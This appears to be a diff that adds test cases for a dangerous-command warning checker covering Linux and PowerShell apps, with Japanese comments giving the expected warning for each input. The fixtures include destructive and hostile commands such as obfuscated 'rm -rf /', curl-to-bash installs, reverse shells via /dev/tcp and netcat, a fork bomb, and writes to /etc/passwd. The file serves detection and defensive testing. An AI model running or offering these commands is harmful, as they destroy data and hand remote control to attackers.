@@ -1,0 +1,815 @@
+# Linux 版と PowerShell 版の両方で試す入力と、出るはずの注意。1 行に 1 つ、タブで区切って書く。
+# 読み方    bash は Linux のシェルで動くもの（PowerShell 版では、bash -c や wsl、ssh で動かす中身として読む）。
+#           同じ は、どちらのアプリでも入力欄にそのまま打つもの
+# 入力      改行は \n、\n の文字そのものは \\n と書く
+# 注意      いちばん重い注意の重さ（危険、注意、なし）と種類。「間違い」は、思ったとおりに動かない書き方の知らせ。種類は warnings.js の KINDS
+# 違い      片方だけ違うときに「PowerShell版：注意 不明（理由）」のように書く。直していない漏れは「未対応」、比べないものは「対象外」。
+#           両方違うときは「 ／ 」でつなぐ
+#
+# どちらかのアプリで注意を直したら、ここに 1 行足して node tools/shared/warnings.js --both を動かす。
+# もう片方で「違う」と出たら、それが横展開の漏れになる。出る注意と種類は --show '入力' で見られる
+
+# ----- ファイルを消す -----
+bash	rm a.txt	注意 消す
+bash	rm -rf /	危険 消す
+bash	rm -rf build	危険 消す
+bash	sudo rm -rf /var	危険 消す
+bash	rm -fr "$dir"/*	危険 消す
+bash	\rm -rf a	危険 消す
+bash	/bin/rm -rf a	危険 消す
+bash	command rm -rf a	危険 消す
+bash	r''m -rf a	危険 消す
+bash	rm${IFS}-rf${IFS}/	危険 消す
+bash	$(which rm) -rf /	危険 消す
+bash	$(true) rm -rf /	危険 消す
+bash	{ rm -rf a; }	危険 消す
+bash	if true; then rm -rf a; fi	危険 消す
+bash	f() { rm -rf a; }; f	危険 消す
+bash	x=1 rm -rf a	危険 消す
+bash	env A=1 rm -rf a	危険 消す
+bash	env -S 'rm x'	注意 消す
+bash	nohup rm -rf a &	危険 消す
+bash	timeout 5 rm -rf a	危険 消す
+bash	nice -n 5 rm -rf a	危険 消す
+bash	taskset -c 0 rm x	注意 消す
+bash	busybox rm -rf a	危険 消す
+bash	echo `rm -rf /`	危険 消す
+bash	echo "$(rm -rf a)"	危険 消す
+bash	rm --help	なし
+bash	echo rm -rf a	なし
+bash	echo 'rm -rf /' > a.sh	なし
+bash	# rm -rf /	なし
+bash	ls # rm -rf /	なし
+bash	command -V rm x	なし
+bash	sudo -l rm x	なし
+bash	find . -name '*.tmp' -delete	危険 消す
+bash	find . -name x -exec rm {} \;	危険 消す
+bash	find . -name x -exec sudo rm {} \;	危険 消す
+bash	find . -name '*.log' -exec gzip {} \;	なし
+bash	find . -print0 | xargs -0 rm	危険 消す
+bash	xargs -a list.txt rm	危険 消す
+bash	ls | xargs shred	危険 消す
+bash	shred a.txt	危険 消す
+bash	truncate -s 0 a.log	注意 消す
+bash	T=$(mktemp -d); rm -rf "$T"	なし	PowerShell版：危険 消す（変数が mktemp で作った場所かどうかまでは調べない）
+bash	T=$(mktemp -d); trap 'rm -rf "$T"' EXIT	なし	PowerShell版：危険 消す（変数が mktemp で作った場所かどうかまでは調べない）
+
+# ----- 大事なファイルと場所 -----
+bash	echo x > /etc/passwd	危険 大事
+bash	echo x >> /etc/passwd	注意 大事
+bash	echo x > /etc//passwd	危険 大事
+bash	echo x > /etc/./passwd	危険 大事
+bash	echo x > /etc/../etc/passwd	危険 大事
+bash	echo x | sudo tee /etc/passwd	危険 大事
+bash	echo x | tee -a /etc/fstab	注意 大事
+bash	cp a /etc/passwd	危険 大事
+bash	cp -t /etc passwd	危険 大事
+bash	cp -t/etc passwd	危険 大事
+bash	cp --target-directory=/etc passwd	危険 大事
+bash	cp --target-directory /etc passwd	危険 大事
+bash	mv --target-directory=/etc a/passwd	危険 大事
+bash	cp passwd /etc	危険 大事
+bash	cp passwd /etc/	危険 大事
+bash	mv a/passwd /etc/	危険 大事
+bash	cp a.conf /etc	なし
+bash	cp /etc/passwd .	なし
+bash	cp -r a /etc/nginx/	なし
+bash	rsync x /etc/passwd	危険 大事
+bash	rsync -a /etc/ /backup/	なし
+bash	mv /etc/passwd /tmp/	危険 大事
+bash	dd if=a of=/etc/passwd	危険 大事
+bash	sed -i 's/a/b/' /etc/passwd	注意 大事
+bash	sed 's/a/b/' /etc/passwd	なし
+bash	sed -n 'w /etc/passwd' x	危険 大事
+bash	perl -pi -e 's/a/b/' /etc/passwd	注意 大事
+bash	sponge /etc/passwd < x	危険 大事
+bash	curl -o /etc/passwd http://a	危険 大事
+bash	wget -O /etc/fstab http://a	危険 大事
+bash	awk '{print > "/etc/passwd"}' f	危険 大事
+bash	f=/etc/passwd; cp x "$f"	危険 大事
+bash	f=/etc/passwd; echo x > "$f"	危険 大事
+bash	f=/etc; echo x > $f/passwd	危険 大事
+bash	f=/etc/passwd; f=/tmp/x; echo x > "$f"	なし
+bash	f=/etc/passwd; rm "$f"	危険 大事
+bash	rm /etc/fstab	危険 大事
+bash	chown nobody /etc/passwd	危険 大事
+bash	chown root:shadow /etc/shadow	なし
+bash	chmod 777 /etc/shadow	危険 大事
+bash	chmod 640 /etc/shadow	なし
+bash	chmod 440 /etc/sudoers.d/a	なし
+bash	chmod o+r /etc/shadow	危険 大事
+bash	chmod 600 /etc/ssh/sshd_config	なし
+bash	chmod -R 777 /	危険 大事
+bash	chown -R app /usr	危険 大事
+bash	python3 -c "open('/etc/passwd','w').write('x')"	危険 大事
+bash	python3 -c "print(open('/etc/passwd').read())"	なし
+bash	python3 -c "import shutil; shutil.copy('x','/etc/passwd')"	危険 大事
+bash	node -e 'require("fs").writeFileSync("/etc/passwd","x")'	危険 大事
+bash	perl -e 'open(F, ">/etc/passwd")'	危険 大事
+
+# ----- 動かす中身が見えないもの -----
+bash	cat x | bash	注意 不明
+bash	cat x | sh -s	注意 不明
+bash	base64 -d x | sh	注意 不明
+bash	cat x | python3	注意 不明
+bash	base64 -d x | perl	注意 不明
+bash	cat x | node -	注意 不明
+bash	base64 -d x | sudo python3	注意 不明
+bash	cat a.json | python3 -m json.tool	なし
+bash	cat a | python3 -c 'print(1)'	なし
+bash	bash -c "$x"	注意 不明
+bash	bash <<< "$x"	注意 不明
+bash	ssh h "$x"	注意 不明
+bash	python3 <<< "$x"	注意 不明
+bash	bash a.sh	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	source ./env.sh	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	eval "$x"	注意 不明	Linux版：間違い 不明（値の決まらない変数だけの eval はよく書くので、軽い知らせにする）
+bash	$cmd a	なし	PowerShell版：注意 不明（値の決まらない変数で動かすときも知らせる）
+bash	awk '{system($0)}' f	注意 不明
+bash	awk '{print | "sh"}' f	注意 不明
+bash	awk '{print "system(x)"}' f	なし
+bash	awk '{print $1 | "sort"}' f	なし
+bash	sed 's/^/echo /e' f	注意 不明
+bash	sed '1e' f	注意 不明
+bash	sed -n '/e rm/p' f	なし
+bash	python3 -c "eval(cmd)"	注意 不明
+bash	python3 -c "exec(open('a').read())"	注意 不明
+bash	python3 -c "import ast; ast.literal_eval(x)"	なし
+bash	python3 -c "import re; re.compile('a')"	なし
+bash	node -e "eval(x)"	注意 不明
+bash	node -e 'console.log(/a/.exec(x))'	なし
+bash	perl -e 'eval $x'	注意 不明
+bash	perl -ne 'eval { print }' f	なし
+bash	php -r 'exec($x);'	注意 不明
+bash	(( $(nproc) > 4 )) && echo many	なし
+bash	x=$(( $(wc -l < a.txt) * 2 ))	なし
+
+# ----- 文字列で渡して動かすもの -----
+bash	bash -c 'rm -rf /'	危険 消す
+bash	bash -lc 'rm -rf a'	危険 消す
+bash	sudo bash -c 'rm -rf a'	危険 消す
+bash	su - bob -c 'rm -rf a'	危険 消す
+bash	bash -c 'ls'	なし
+bash	bash -n -c 'rm -rf /'	なし
+bash	bash -nc 'rm -rf /'	なし
+bash	echo 'rm -rf /' | bash	危険 消す
+bash	echo 'rm -rf /' | bash -n	なし
+bash	echo 'ls' | bash	なし
+bash	echo '# rm -rf /' | bash	なし
+bash	printf 'ls\\nrm -rf /\\n' | sh	危険 消す
+bash	bash <<< 'rm -rf /'	危険 消す
+bash	bash -n <<< 'rm -rf /'	なし
+bash	bash <<'EOF'\nrm -rf /\nEOF	危険 消す
+bash	bash <<'EOF'\nls\nEOF	なし
+bash	bash < <(echo 'rm -rf /')	危険 消す
+bash	bash <(echo 'rm -rf /')	危険 消す
+bash	eval 'rm -rf /'	危険 消す
+bash	eval "$(echo 'rm -rf /')"	危険 消す
+bash	echo 'rm -rf /' | xargs -I{} bash -c {}	危険 消す
+bash	ssh h 'rm -rf a'	危険 消す
+bash	ssh -p 22 h rm -rf a	危険 消す
+bash	echo 'rm -rf /' | ssh h bash	危険 消す
+bash	awk 'BEGIN{system("rm -rf /")}'	危険 消す
+bash	awk '{cmd="rm -rf /"; cmd | getline x; close(cmd)}' f	危険 消す
+bash	sed -n '1e rm -rf /' f	危険 消す
+bash	python3 -c "import os; os.system('rm -rf /')"	危険 消す
+bash	python3 -c "# os.system('rm -rf /')"	なし
+bash	python3 -c "print('os.system(x)')"	なし
+bash	python3 -c "import subprocess; subprocess.run(['rm','-rf','/'])"	危険 消す
+bash	python3 -c "import subprocess; subprocess.run(('rm','-rf','/'))"	危険 消す
+bash	python3 -c "import subprocess; subprocess.run(['ls', d])"	なし
+bash	python3 -c "import os; os.execv('/bin/rm',['rm','-rf','/'])"	危険 消す
+bash	python3 -c "exec('import os; os.system(\\"rm -rf /\\")')"	注意 不明
+bash	python3 -c "import shutil; shutil.rmtree('/a')"	危険 消す
+bash	python3 -c "# shutil.rmtree('/')"	なし
+bash	python3 <<< "import os; os.system('rm -rf /')"	危険 消す
+bash	echo "import shutil; shutil.rmtree('/a')" | python3	危険 消す
+bash	node -e 'require("child_process").execSync("rm -rf /")'	危険 消す
+bash	node -e 'require("child_process").spawn("rm",["-rf","/"])'	危険 消す
+bash	node -e "// fs.unlinkSync('a')"	なし
+bash	perl -e 'system("rm","-rf","/")'	危険 消す
+bash	perl -e '1; # unlink "a"'	なし
+bash	ruby -e 'system("rm -rf /")'	危険 消す
+
+# ----- 変数に入れてから動かすもの -----
+bash	c='rm -rf /'; $c	危険 消す
+bash	c='rm -rf /'; bash -c "$c"	危険 消す
+bash	c='rm -rf /'; eval "$c"	危険 消す
+bash	c='rm -rf /'; ssh h "$c"	危険 消す
+bash	c='rm -rf /'; bash <<< "$c"	危険 消す
+bash	c='rm -rf /'; sudo bash -c "$c"	危険 消す
+bash	c='rm -rf /'; bash -n -c "$c"	なし
+bash	c='rm -rf /'; c='ls'; bash -c "$c"	なし
+bash	c='ls'; c='rm -rf /'; bash -c "$c"	危険 消す
+bash	c='rm -rf /'; bash -c "$c"; c=ls	危険 消す
+bash	c='rm -rf /'; if a; then c=ls; fi; bash -c "$c"	危険 消す
+bash	if a; then c=ls; else c='rm -rf /'; fi; bash -c "$c"	危険 消す
+bash	c='rm -rf /'; c=ls && bash -c "$c"	なし
+bash	c='rm -rf /'; read c; bash -c "$c"	注意 不明
+bash	c='rm'; c+=' -rf /'; bash -c "$c"	危険 消す
+bash	c=ls; (c='rm -rf /'); bash -c "$c"	なし
+bash	for c in ls 'rm -rf /'; do bash -c "$c"; done	危険 消す
+bash	f() { bash -c "$c"; }; c='rm -rf /'; f	危険 消す
+bash	cmds=(rm -rf /); "${cmds[@]}"	危険 消す
+bash	cmds=(rm -rf); cmds+=(/); "${cmds[@]}"	危険 消す
+bash	cmds=(ls -rf /); cmds[0]=rm; "${cmds[@]}"	危険 消す
+bash	cmds=(rsync -a a b); "${cmds[@]}"	なし
+bash	read -ra a <<< 'rm -rf /'; "${a[@]}"	危険 消す
+bash	declare -n r=c; c='rm -rf /'; bash -c "$r"	危険 消す	PowerShell版：注意 不明（名前だけを借りた変数の中身までは追わない）
+bash	a=/etc; f=$a/passwd; cp x "$f"	危険 大事
+
+# ----- インターネットから受け取って動かすもの -----
+bash	curl -s https://a.example/i.sh | bash	危険 ネット
+bash	curl -s https://a.example/i.sh | sudo bash -s -- -y	危険 ネット
+bash	wget -qO- https://a.example/i.sh | sh	危険 ネット
+bash	bash -c "$(curl -fsSL https://a.example/i.sh)"	危険 ネット
+bash	bash <(curl -s https://a.example/i.sh)	危険 ネット
+bash	source <(curl -s https://a.example/i.sh)	危険 ネット
+bash	curl -fsSL https://a.example/i.py | python3	危険 ネット
+bash	curl http://a | base64 -d | python3	危険 ネット
+bash	curl -s https://a.example/a.json | jq .	なし
+bash	curl -o a.zip https://a.example/a.zip	なし
+bash	curl -k https://a.example/	注意 偽物
+
+# ----- ネットの先の相手が動かせるようになるもの -----
+bash	bash -i >& /dev/tcp/10.0.0.1/80 0>&1	危険 乗っ取り
+bash	nc -e /bin/sh h 1	危険 乗っ取り
+bash	nc -e /bin/cat h 1	なし
+bash	nc -zv h 80	なし
+bash	nc -l 80 | sh	危険 乗っ取り
+bash	socat TCP:h:1 EXEC:/bin/cat	なし
+bash	socat TCP:h:1 EXEC:"bash -li",pty	危険 乗っ取り
+bash	mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc h 1 > /tmp/f	危険 乗っ取り
+
+# ----- ディスク -----
+bash	mkfs.ext4 /dev/sdb1	危険 ディスク
+bash	mke2fs -n /dev/sda1	なし
+bash	dd if=a.iso of=/dev/sdb	危険 ディスク
+bash	dd if=/dev/sda of=a.img	なし
+bash	echo x > /dev/sda	危険 ディスク
+bash	cat a > /dev/null	なし
+bash	wipefs -a /dev/sdb	危険 消す
+bash	wipefs /dev/sdb	なし
+bash	fdisk -l	なし
+bash	fdisk -x /dev/sda	なし
+bash	sfdisk -d /dev/sda	なし
+bash	parted /dev/sda print	なし
+bash	parted /dev/sda mklabel gpt	危険 ディスク
+bash	mkswap /swapfile	なし
+bash	cryptsetup luksFormat /dev/sdb1	危険 消す
+bash	pvcreate /dev/sdb1	危険 ディスク
+bash	lvremove vg0/data	危険 消す
+
+# ----- 止める -----
+bash	kill 123	なし	PowerShell版：注意 止まる（Stop-Process と同じ重さにそろえる）
+bash	kill -9 123	注意 止まる
+bash	kill -n 0 $pid	なし
+bash	kill -0 123	なし
+bash	kill -l	なし
+bash	kill -HUP $(pidof nginx)	なし	PowerShell版：注意 止まる（Stop-Process と同じ重さにそろえる）
+bash	kill -9 -1	危険 止まる
+bash	reboot	注意 止まる
+bash	shutdown -h now	注意 止まる
+bash	shutdown -c	なし
+bash	init 0	注意 止まる
+bash	systemctl reboot	注意 止まる
+bash	systemctl --dry-run reboot	なし
+bash	systemctl status nginx	なし
+bash	:(){ :|:& };:	危険 増える
+
+# ----- 通信と、動いている Linux の設定 -----
+bash	iptables -F	危険 通信
+bash	iptables -L	なし
+bash	iptables -X A	なし
+bash	iptables -P INPUT DROP	危険 通信
+bash	nft flush ruleset	危険 通信
+bash	nft delete table inet filter	危険 通信
+bash	nft delete chain inet filter input	危険 通信
+bash	nft delete rule inet filter input handle 3	なし
+bash	nft destroy table x2	危険 通信
+bash	ufw disable	危険 通信
+bash	ufw reset	危険 通信
+bash	ufw status	なし
+bash	firewall-cmd --panic-on	危険 通信
+bash	firewall-cmd --panic-off	注意 通信
+bash	systemctl stop sshd	危険 通信
+bash	echo 1 > /proc/sys/net/ipv4/ip_forward	注意 設定
+bash	echo 3 > /proc/sys/vm/drop_caches	なし
+bash	sysctl -w vm.swappiness=10	注意 設定
+
+# ----- 権限とユーザー -----
+bash	chmod 777 a	注意 権限
+bash	chmod 755 a	なし
+bash	chmod a+rwX d	注意 権限
+bash	chmod -R 755 /srv/app	なし	PowerShell版：注意 権限（まとめて元に戻せないことを知らせる）
+bash	chmod 4755 a	注意 権限
+bash	chmod u+s a	注意 権限
+bash	userdel -r bob	危険 消す
+bash	userdel bob	なし	PowerShell版：注意 消す（作り直しても、もとの番号に戻らないことを知らせる）
+bash	passwd bob	なし	PowerShell版：注意 パスワード（相手を確かめることを知らせる）
+bash	passwd -S -a	なし
+
+# ----- そのほかの Linux のコマンド -----
+bash	crontab -r	危険 消す
+bash	crontab -l	なし
+bash	rsync -a --delete a/ b/	注意 消す	PowerShell版：危険 消す（robocopy /MIR と同じ重さにそろえる）
+bash	rsync -an --delete a/ b/	なし
+bash	sort a > a	危険 消す
+bash	apt remove nginx	注意 消す
+bash	apt list	なし
+bash	tmux kill-server	注意 止まる
+bash	gpg --passphrase x -c a	注意 秘密
+bash	ssh -o StrictHostKeyChecking=no host	注意 偽物
+
+# ----- git、docker、kubectl（どちらのアプリでも、そのまま打つもの） -----
+同じ	git status	なし
+同じ	git reset --hard	危険 消す
+同じ	git reset --hard --no-hard HEAD	なし
+同じ	git checkout .	危険 消す
+同じ	git checkout -- f	危険 消す
+同じ	git checkout main -- f	危険 消す
+同じ	git checkout -f main	危険 消す
+同じ	git checkout main	なし
+同じ	git restore a.txt	危険 消す
+同じ	git restore --staged a.txt	なし
+同じ	git restore --staged --worktree a.txt	危険 消す
+同じ	git clean -fd	危険 消す
+同じ	git clean -n	なし
+同じ	git clean -fdxn	なし
+同じ	git clean -i	危険 消す
+同じ	git push	なし
+同じ	git push --force	危険 履歴
+同じ	git push -f origin main	危険 履歴
+同じ	git push origin +main	危険 履歴
+同じ	git push --force-with-lease	なし	PowerShell版：注意 履歴（リモートの履歴が変わることを知らせる）
+同じ	git push --mirror	危険 消す
+同じ	git push origin --delete old	注意 消す
+同じ	git push origin :old	注意 消す
+同じ	git branch -D old	注意 消す
+同じ	git stash drop	注意 消す
+同じ	docker ps	なし
+同じ	docker rm -f web	なし	PowerShell版：注意 消す（コンテナの中のデータが消えることを知らせる）
+同じ	docker system prune	注意 消す
+同じ	docker system prune -af --volumes	危険 消す
+同じ	docker volume rm data	危険 消す
+同じ	docker compose down	なし
+同じ	docker compose down -v	危険 消す
+同じ	kubectl get pods	なし
+同じ	kubectl delete ns prod	危険 消す
+同じ	kubectl delete pod a	注意 対象	PowerShell版：注意 消す（消したものが戻らないことを知らせる）
+同じ	kubectl delete pod a --dry-run=client -o yaml	なし
+同じ	kubectl delete pods --all -n dev	危険 消す
+同じ	kubectl drain n1 --ignore-daemonsets --delete-emptydir-data	注意 止まる
+
+# ----- AWS CLI -----
+同じ	aws s3 ls s3://b/	なし
+同じ	aws s3 ls s3://b/x*	間違い 印
+同じ	aws s3 cp a.txt s3://b/	なし
+同じ	aws s3 cp a.txt s3://b/ --acl public-read	危険 公開
+同じ	aws s3 cp a.txt s3://b/ --acl private	なし
+同じ	aws s3 cp a.txt s3://b/ --no-verify-ssl	注意 偽物
+同じ	aws s3 cp a b	間違い エラー
+同じ	aws s3 rm s3://b/a.txt	注意 消す
+同じ	aws s3 rm s3://b/logs/ --recursive	危険 消す
+同じ	aws s3 rm s3://b/logs/ --recursive --dryrun	なし
+同じ	aws s3 rm s3://b/logs/*.log	間違い 印
+同じ	aws s3 sync ./dist s3://b	なし
+同じ	aws s3 sync ./dist s3://b --delete	注意 消す
+同じ	aws s3 sync ./dist s3://b --delete --dryrun	なし
+同じ	aws s3 mv s3://b/a/ s3://b/c/ --recursive	注意 消す
+同じ	aws s3 rb s3://b	なし
+同じ	aws s3 rb s3://b --force	危険 消す
+同じ	aws s3 presign s3://b/a	注意 秘密
+同じ	aws ec2 describe-instances	なし
+同じ	aws ec2 describe-instance	間違い ない操作
+同じ	aws ec2 describe-instances --instance-ids i-1,i-2	間違い つなぎ
+同じ	aws ec2 stop-instances --instance-ids i-1	注意 ディスク
+同じ	aws ec2 stop-instances --instance-ids i-1 --dry-run	なし
+同じ	aws ec2 terminate-instances --instance-ids i-1	危険 消す
+同じ	aws ec2 terminate-instances --instance-ids i-1 --dry-run	なし
+同じ	aws ec2 create-key-pair --key-name a	注意 秘密
+同じ	aws ec2 create-key-pair --key-name a > a.json	なし
+同じ	aws ec2 get-password-data --instance-id i-1	なし
+同じ	aws ec2 get-password-data --instance-id i-1 --priv-launch-key k	注意 秘密
+同じ	aws ec2 delete-volume --volume-id v	注意 消す
+同じ	aws rds delete-db-instance --db-instance-identifier x	注意 消す
+同じ	aws rds generate-db-auth-token --hostname h --port 3306 --username u	注意 秘密
+同じ	aws dynamodb delete-table --table-name t	注意 消す
+同じ	aws cloudformation delete-stack --stack-name s	危険 消す
+同じ	aws ecs update-service --cluster c --service s --desired-count 0	注意 止まる
+同じ	aws ecs update-service --cluster c --service s --desired-count 2	なし
+同じ	aws iam delete-user --user-name bob	注意 消す
+同じ	aws iam create-access-key --user-name a	注意 秘密
+同じ	aws iam create-login-profile --user-name a --password p	なし
+同じ	aws configure list	なし
+同じ	aws configure get region	なし
+同じ	aws configure get aws_secret_access_key	注意 秘密
+同じ	aws configure export-credentials	注意 秘密
+同じ	aws sts get-caller-identity	なし
+同じ	aws sts get-session-token	注意 秘密
+同じ	aws sts assume-role --role-arn a --role-session-name b	注意 秘密
+同じ	aws secretsmanager get-secret-value --secret-id x	注意 秘密
+同じ	aws secretsmanager get-secret-value --secret-id x > a.txt	なし
+同じ	aws secretsmanager batch-get-secret-value --secret-id-list a	注意 秘密
+同じ	aws secretsmanager get-random-password	注意 秘密
+同じ	aws secretsmanager list-secrets	なし
+同じ	aws ssm get-parameter --name x	なし
+同じ	aws ssm get-parameter --name x --with-decryption	注意 秘密
+同じ	aws ssm get-parameters-by-path --path / --with-decryption	注意 秘密
+同じ	aws ssm send-command --instance-ids i-1 --document-name AWS-RunShellScript --parameters 'commands=["rm -rf /"]'	危険 消す
+同じ	aws ssm send-command --instance-ids i-1 --document-name AWS-RunShellScript --parameters 'commands=["ls"]'	なし
+同じ	aws ssm send-command --instance-ids i-1 --document-name AWS-RunShellScript --parameters file://a.json	注意 不明
+同じ	aws ecs execute-command --cluster c --task t --interactive --command "rm -rf /"	危険 消す
+同じ	aws ecs execute-command --cluster c --task t --interactive --command "/bin/sh"	なし
+同じ	aws ecr get-login-password	注意 秘密
+同じ	aws ecr get-login-password | docker login --username AWS --password-stdin a.example	なし
+同じ	aws ecr get-authorization-token	注意 秘密
+同じ	aws kms decrypt --ciphertext-blob fileb://a	注意 秘密
+同じ	aws kms generate-data-key --key-id k --key-spec AES_256	注意 秘密
+同じ	aws eks get-token --cluster-name c	注意 秘密
+同じ	aws lambda invoke --function-name f --payload file://p.json out.json	間違い base64
+同じ	aws lambda invoke --function-name f --payload fileb://p.json out.json	なし
+同じ	aws lambda invoke --function-name f --payload '{"a":1}' out.json	間違い base64
+同じ	aws lambda invoke --function-name f --cli-binary-format raw-in-base64-out --payload file://p.json out.json	なし
+
+# ----- どちらのアプリでも打つ、データベースと構築の道具 -----
+同じ	terraform plan	なし
+同じ	terraform destroy	危険 消す
+同じ	terraform apply -auto-approve	注意 消す
+同じ	mysql -e "DROP TABLE t"	危険 消す
+同じ	mysql -e "DELETE FROM t"	危険 消す
+同じ	mysql -e "DELETE FROM t WHERE id=1"	なし
+同じ	mysql -e "SELECT 1"	なし
+同じ	psql -c "UPDATE t SET a=1"	危険 消す
+同じ	redis-cli FLUSHALL	危険 消す
+同じ	sqlcmd -Q "DROP DATABASE a"	危険 消す	Linux版：対象外（sqlcmd は、Linux 版の辞書にない）
+同じ	redis-cli GET a	なし
+bash	mysql -e 'DROP TABLE t'	危険 消す
+bash	ssh h "mysql -e 'DELETE FROM t'"	危険 消す
+
+# ----- 書き方の細かい違い（いらない注意が出ないことも見る） -----
+bash	chmod 644 /etc/passwd	なし
+bash	bash -n a.sh	なし
+bash	perl -e '# unlink "a"'	なし
+bash	node -e "/* fs.unlinkSync('a') */ 1"	なし
+bash	chown root /etc/passwd	なし
+bash	chown :shadow /etc/shadow	なし
+bash	awk '{print $1}' a.txt	なし
+bash	awk '/system(x)/ {print}' a.txt	なし
+bash	sed 's/a/b/' a.txt	なし
+bash	sed -n '1,3p' /etc/passwd	なし
+bash	curl -O https://a.b/c	なし
+bash	cat /etc/passwd | awk -F: '{print $1}'	なし
+bash	python3 a.txt <<< 'x'	なし
+bash	python3 -c "re.exec('a')"	なし
+bash	nft list ruleset	なし
+bash	cat <<EOF > /dev/null\nrm -rf /\nEOF	なし
+bash	python3 -V	なし
+bash	node -e "/a/.exec('b')"	なし
+bash	chown bob /etc/shadow	危険 大事
+bash	chmod 666 /etc/passwd	危険 大事
+bash	chmod 644 /etc/shadow	危険 大事
+bash	echo 'import os; os.system("rm -rf /")' | python3	危険 消す
+bash	python3 <<< 'import shutil; shutil.rmtree("/")'	危険 消す
+bash	cat x | node	注意 不明
+bash	cat x | php	注意 不明
+bash	sudo bash <<< 'rm -rf /'	危険 消す
+bash	sed -i.bak 's/a/b/' /etc/passwd	なし
+bash	cat x | sponge /etc/passwd	危険 大事
+bash	curl -o /etc/passwd https://a.b/c	危険 大事
+bash	curl https://a.b/c --output /etc/passwd	危険 大事
+bash	wget -O /etc/passwd https://a.b/c	危険 大事
+bash	sed 's/a/b/w /etc/passwd' x	危険 大事
+bash	awk '{print > "/etc/passwd"}' x	危険 大事
+bash	cp a/passwd /etc	危険 大事
+bash	cp x /etc//passwd	危険 大事
+bash	cp x /etc/./passwd	危険 大事
+bash	cp x /etc/../etc/passwd	危険 大事
+bash	f=/etc/passwd; echo x > $f	危険 大事
+bash	awk 'BEGIN{"rm -rf /" | getline x}'	危険 消す
+bash	awk '{system($0)}' x	注意 不明
+bash	awk '{print | "bash"}' x	注意 不明
+bash	sed '1e rm -rf /' x	危険 消す
+bash	sed 's/a/b/e' x	注意 不明
+bash	python3 -c "exec(x)"	注意 不明
+bash	python3 -c "import os; os.execv('/bin/rm', ['rm','-rf','/'])"	危険 消す
+bash	c='rm -rf /'; echo "$c" | bash	危険 消す
+bash	d=/; rm -rf $d	危険 消す
+bash	cat <<EOF | bash\nrm -rf /\nEOF	危険 消す
+bash	python3 - <<'EOF'\nimport shutil\nshutil.rmtree('/')\nEOF	危険 消す
+bash	bash -c "$c"	注意 不明
+bash	c=$(cat x); bash -c "$c"	注意 不明
+bash	if [ "$1" ]; then c='rm -rf /'; else c=ls; fi; bash -c "$c"	危険 消す
+bash	[ -z "$c" ] && c='rm -rf /'; bash -c "$c"	危険 消す
+bash	[ -z "$c" ] && c='ls' && bash -c "$c"	なし
+bash	case $1 in a) c=ls ;; b) c='rm -rf /' ;; esac; $c	危険 消す
+bash	(c='rm -rf /'); c=ls; $c	なし
+bash	(c='rm -rf /'; bash -c "$c")	危険 消す
+bash	c=ls; (c='rm -rf /'); $c	なし
+bash	for f in /etc/passwd /etc/hosts; do cp x $f; done	危険 大事
+bash	while true; do $c; c='rm -rf /'; done	危険 消す
+bash	f() { $c; }; c='rm -rf /'; f	危険 消す
+bash	c=ls; f() { local c='rm -rf /'; echo; }; echo $c	なし
+bash	a=rm; b=-rf; $a $b /	危険 消す
+bash	a=/; b=$a; rm -rf "$b"	危険 消す
+bash	c=rm; c+=' -rf /'; $c	危険 消す
+bash	c=(rm); c+=(-rf /); "${c[@]}"	危険 消す
+bash	read c; bash -c "$c"	注意 不明
+bash	while read c; do bash -c "$c"; done < f	注意 不明
+bash	export c='rm -rf /'; bash -c '$c'	危険 消す
+bash	c='rm -rf /'; bash -c '$c'	なし	PowerShell版：注意 不明（変数が子のシェルに渡るかまでは調べない）
+bash	c='rm -rf /' bash -c '$c'	危険 消す
+bash	bash -c 'x=rm; $x -rf /'	危険 消す
+bash	bash -c '$1' _ 'rm -rf /'	危険 消す	PowerShell版：注意 不明（bash -c の後ろに書いた値までは追わない）
+bash	bash -c 'for x in rm; do $x -rf /; done'	危険 消す
+bash	eval 'c="rm -rf /"'; $c	危険 消す
+bash	p=/etc; cp x "$p/hosts"	なし
+bash	p=/etc; cp x "$p/passwd"	危険 大事
+bash	set -e; d=/etc; cd /tmp; rm -rf "$d"	危険 消す
+bash	echo '$c'	なし
+bash	c='rm -rf /'; echo "$c"	なし
+bash	c='rm -rf /'; echo $c > /dev/null	なし
+bash	$'rm' -rf /	危険 消す
+bash	bash -c $'rm -rf /\\n'	危険 消す
+bash	printf '%s\\n' 'rm -rf /' | sh	危険 消す
+bash	printf 'rm -rf /\\n' | sh	危険 消す
+bash	echo -e 'ls\\nrm -rf /' | bash	危険 消す
+bash	echo 'rm -rf /' | tee a | bash	危険 消す
+bash	echo 'rm -rf /' | sudo -u root bash	危険 消す
+bash	bash --norc --noprofile -n x.sh	なし
+bash	bash x.sh -n	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	bash -x x.sh	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	bash -o noexec x.sh	なし
+bash	bash x.sh -c 'rm -rf /'	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	bash --version	なし
+bash	bash -xc 'rm -rf /'	危険 消す
+bash	bash -s <<< 'rm -rf /'	危険 消す
+bash	bash -s arg < a.sh	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	python3 < a.py	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	python3	なし
+bash	python3 -c 'print(1)'	なし
+bash	cat a.py | python3 -c 'import sys; print(sys.stdin.read())'	なし
+bash	cat a | python3 b.py	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	curl https://a.b | python3	危険 ネット
+bash	curl https://a.b | sudo python3 -	危険 ネット
+bash	python3 -c "import subprocess; subprocess.run('rm -rf /', shell=True)"	危険 消す
+bash	python3 -c "import os; os.system('rm -rf ' + d)"	危険 消す	Linux版：注意 不明（つないだ変数の中身までは読まない）
+bash	python3 -c "import os; os.system(cmd)"	注意 不明
+bash	python3 -c "import os; os.system(f'rm -rf {d}')"	危険 消す	Linux版：注意 不明（つないだ変数の中身までは読まない）
+bash	python3 -c "exec('import os; os.system(\"rm -rf /\")')"	危険 消す
+bash	python3 -c "re.compile('a')"	なし
+bash	python3 -c "x = 'os.system(1)'"	なし
+bash	python3 -c "model.eval(); print(1)"	なし
